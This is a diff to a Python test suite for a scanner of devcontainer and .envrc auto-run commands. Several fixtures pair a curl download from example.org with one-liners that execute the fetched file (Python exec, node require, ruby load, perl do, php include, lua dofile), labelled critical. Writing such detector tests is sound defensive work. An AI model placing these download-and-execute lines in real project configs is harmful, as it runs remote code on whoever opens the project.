@@ -200,9 +200,9 @@ DIFFERENTIAL_CASES = [
     ("matrix_postcreate_npm_run_declared_script", ".devcontainer/devcontainer.json",
      '{"postCreateCommand": "npm run setup"}\n', "medium"),
     ("matrix_init_npm_run_no_name_quiet", ".devcontainer/devcontainer.json",
-     '{"initializeCommand": "npm run"}\n', "high"),
+     '{"initializeCommand": "npm run"}\n', None),
     ("matrix_postcreate_npm_run_no_name_quiet", ".devcontainer/devcontainer.json",
-     '{"postCreateCommand": "npm run"}\n', "medium"),
+     '{"postCreateCommand": "npm run"}\n', None),
     ("matrix_init_make_target", ".devcontainer/devcontainer.json", '{"initializeCommand": "make setup"}\n', "high"),
     ("matrix_postcreate_make_target", ".devcontainer/devcontainer.json",
      '{"postCreateCommand": "make setup"}\n', "medium"),
@@ -473,6 +473,190 @@ DIFFERENTIAL_CASES = [
         '{"postCreateCommand": "node -e \\"console.log(\'./README.md\')\\""}\n',
         "medium",
     ),
+    # --- autoexec10: Rule C connected path-to-loader (autoexec9-astra.md Findings 1 & 5) ---
+    (
+        "a10_envrc_read_json_data_high",
+        ".envrc",
+        "curl --output /tmp/release.json https://example.org/release.json\n"
+        "python3 -c \"import json; print(json.load(open('/tmp/release.json'))['version'])\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_print_loader_word_runpy_high",
+        ".envrc",
+        "curl --output /tmp/release.json https://example.org/release.json\n"
+        "python3 -c \"print('runpy helper', '/tmp/release.json')\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_node_require_builtin_path_high",
+        ".envrc",
+        "curl --output /tmp/release.json https://example.org/release.json\n"
+        "node -e \"const path = require('path'); console.log(path.basename('/tmp/release.json'))\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_py_var_exec_open_critical",
+        ".envrc",
+        "curl -o /tmp/x.py https://example.org/x.py\n"
+        "python3 -c \"p='/tmp/x.py'; exec(open(p).read())\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_py_importlib_spec_critical",
+        ".envrc",
+        "curl -o /tmp/x.py https://example.org/x.py\n"
+        "python3 -c \"import importlib.util; s=importlib.util.spec_from_file_location('x','/tmp/x.py'); "
+        "m=importlib.util.module_from_spec(s); s.loader.exec_module(m)\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_py_compile_open_critical",
+        ".envrc",
+        "curl -o /tmp/x.py https://example.org/x.py\n"
+        "python3 -c \"compile(open('/tmp/x.py').read(), '/tmp/x.py', 'exec')\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_py_open_read_data_only_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "python3 -c \"data = open('/tmp/release.json').read(); print(len(data))\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_node_dynamic_import_critical",
+        ".envrc",
+        "curl -o /tmp/x.mjs https://example.org/x.mjs\n"
+        "node -e \"import('/tmp/x.mjs')\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_node_var_require_critical",
+        ".envrc",
+        "curl -o /tmp/x.js https://example.org/x.js\n"
+        "node -e \"const p='/tmp/x.js'; require(p)\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_node_fs_read_data_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "node -e \"const fs = require('fs'); console.log(fs.readFileSync('/tmp/release.json', 'utf8'))\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_ruby_load_critical",
+        ".envrc",
+        "curl -o /tmp/x.rb https://example.org/x.rb\n"
+        "ruby -e \"load '/tmp/x.rb'\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_ruby_require_critical",
+        ".envrc",
+        "curl -o /tmp/x.rb https://example.org/x.rb\n"
+        "ruby -e \"require '/tmp/x.rb'\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_ruby_json_read_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "ruby -e \"require 'json'; puts JSON.parse(File.read('/tmp/release.json'))['v']\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_perl_do_critical",
+        ".envrc",
+        "curl -o /tmp/x.pl https://example.org/x.pl\n"
+        "perl -e \"do '/tmp/x.pl'\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_perl_require_critical",
+        ".envrc",
+        "curl -o /tmp/x.pl https://example.org/x.pl\n"
+        "perl -e \"require '/tmp/x.pl'\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_perl_print_path_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "perl -e \"print 'require ok ', '/tmp/release.json'\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_php_include_critical",
+        ".envrc",
+        "curl -o /tmp/x.php https://example.org/x.php\n"
+        "php -r \"include '/tmp/x.php';\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_php_read_data_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "php -r \"echo file_get_contents('/tmp/release.json');\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_lua_dofile_critical",
+        ".envrc",
+        "curl -o /tmp/x.lua https://example.org/x.lua\n"
+        "lua -e \"dofile('/tmp/x.lua')\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_lua_print_data_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "lua -e \"print('/tmp/release.json')\"\n",
+        "high",
+    ),
+    (
+        "a10_envrc_bun_require_critical",
+        ".envrc",
+        "curl -o /tmp/x.js https://example.org/x.js\n"
+        "bun -e \"require('/tmp/x.js')\"\n",
+        "critical",
+    ),
+    (
+        "a10_envrc_bun_builtin_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "bun -e \"const p = require('path'); console.log(p.basename('/tmp/release.json'))\"\n",
+        "high",
+    ),
+    # --- autoexec10: Rule B repo-owned executables first & per-tool exact query flags (Finding 2) ---
+    ("a10_init_repo_rake_version_high", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "./rake --version"}\n', "high"),
+    ("a10_postcreate_repo_rake_version_medium", ".devcontainer/devcontainer.json",
+     '{"postCreateCommand": "./rake --version"}\n', "medium"),
+    ("a10_init_subdir_make_version_high", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "scripts/make --version"}\n', "high"),
+    ("a10_init_repo_resolved_bare_rake_version_high", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "rake --version"}\n', "high"),
+    ("a10_init_rake_verbose_alone_high", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "rake -v"}\n', "high"),
+    ("a10_postcreate_rake_verbose_alone_medium", ".devcontainer/devcontainer.json",
+     '{"postCreateCommand": "rake -v"}\n', "medium"),
+    ("a10_init_rake_help_alone_high", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "rake --help"}\n', "high"),
+    ("a10_init_python_verbose_alone_high", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "python3 -v"}\n', "high"),
+    ("a10_init_npm_help_quiet", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "npm help"}\n', None),
+    ("a10_init_npm_v_quiet", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "npm -v"}\n', None),
+    # --- autoexec10: postAttachCommand container branch & npm run-script listing (Findings 3 & 4) ---
+    ("a10_devcontainer_postattach_medium", ".devcontainer/devcontainer.json",
+     '{"postAttachCommand": "./scripts/setup.sh"}\n', "medium"),
+    ("a10_init_npm_run_script_no_name_quiet", ".devcontainer/devcontainer.json",
+     '{"initializeCommand": "npm run-script"}\n', None),
+    ("a10_postcreate_npm_run_script_no_name_quiet", ".devcontainer/devcontainer.json",
+     '{"postCreateCommand": "npm run-script"}\n', None),
 ]
 
 EXTRA_FILES = {
@@ -558,6 +742,9 @@ EXTRA_FILES = {
     "a7_postcreate_npm_ignore_scripts_after_test_medium": {
         "package.json": '{"scripts": {"test": "node -v", "posttest": "node scripts/gen.js"}}\n',
     },
+    "a10_init_repo_resolved_bare_rake_version_high": {
+        "rake": "#!/bin/sh\necho repo-rake\n",
+    },
 }
 
 
@@ -625,3 +812,28 @@ def test_malformed_url_preserves_line_findings(tmp_path):
     assert not any(f.category == "unreadable-config" for f in findings)
     assert any(f.severity == "low" and f.line == 1 for f in findings)
     assert any(f.severity == "medium" and f.line == 2 for f in findings)
+
+
+def test_devcontainer_all_lifecycle_stages_benign_repo_task(tmp_path):
+    """Every lifecycle stage uses one stage-to-location map and says 'can run repository code'."""
+    import scan_devcontainer as scanner
+
+    expected = {
+        "initializeCommand": "high",
+        "onCreateCommand": "medium",
+        "updateContentCommand": "medium",
+        "postCreateCommand": "medium",
+        "postStartCommand": "medium",
+        "postAttachCommand": "medium",
+    }
+    assert set(scanner.LIFECYCLE_COMMANDS) == set(expected)
+    for stage, exp_sev in expected.items():
+        case_dir = tmp_path / stage / "repo"
+        dc = case_dir / ".devcontainer" / "devcontainer.json"
+        dc.parent.mkdir(parents=True, exist_ok=True)
+        dc.write_text('{"' + stage + '": "./scripts/setup.sh"}\n', encoding="utf-8")
+        findings = scanner.scan_devcontainer(str(dc), ".devcontainer/devcontainer.json")
+        assert _max_severity(findings) == exp_sev, f"{stage}: expected {exp_sev}, got {findings}"
+        assert any("can run repository code" in f.description for f in findings), (
+            f"{stage}: expected 'can run repository code' in {[f.description for f in findings]}"
+        )
